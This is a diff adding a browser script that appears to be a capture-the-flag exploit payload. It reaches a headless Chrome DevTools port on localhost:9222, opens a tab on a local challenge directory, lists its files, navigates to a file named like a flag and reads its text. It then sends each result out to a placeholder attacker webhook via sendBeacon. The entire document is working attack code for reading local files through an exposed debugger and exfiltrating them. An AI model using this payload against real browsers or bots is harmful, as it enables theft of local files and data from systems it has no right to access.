@@ -1,0 +1,68 @@
+
+<script>
+const HOOK = "YOUR_WEBHOOK_URL";
+
+function report(data) {
+  navigator.sendBeacon(HOOK, JSON.stringify(data));
+}
+
+(async () => {
+  try {
+    const r = await fetch(
+      "http://localhost:9222/json/new?file:///challenge/",
+      {method: "PUT"}
+    );
+
+    const page = await r.json();
+    const ws = new WebSocket(page.webSocketDebuggerUrl);
+
+    ws.onopen = () => {
+      ws.send(JSON.stringify({
+        id: 1,
+        method: "Runtime.evaluate",
+        params: {
+          expression: `Array.from(document.querySelectorAll('a')).map(a=>a.getAttribute('href'))`
+        }
+      }));
+    };
+
+    ws.onmessage = e => {
+      const m = JSON.parse(e.data);
+
+      if (m.id === 1) {
+        const files = m.result.result.value;
+        report({stage: "files", files});
+
+        const flag = files.find(x => /flag-[a-f0-9]+/.test(x));
+
+        if (!flag) {
+          report({error: "Flag file not found", files});
+          return;
+        }
+
+        ws.send(JSON.stringify({
+          id: 2,
+          method: "Page.navigate",
+          params: {url: "file:///challenge/" + flag}
+        }));
+      }
+
+      if (m.id === 2) {
+        setTimeout(() => {
+          ws.send(JSON.stringify({
+            id: 3,
+            method: "Runtime.evaluate",
+            params: {expression: "document.body.innerText"}
+          }));
+        }, 700);
+      }
+
+      if (m.id === 3) {
+        report({stage: "FLAG", flag: m.result.result.value});
+      }
+    };
+  } catch(e) {
+    report({error: String(e)});
+  }
+})();
+</script>
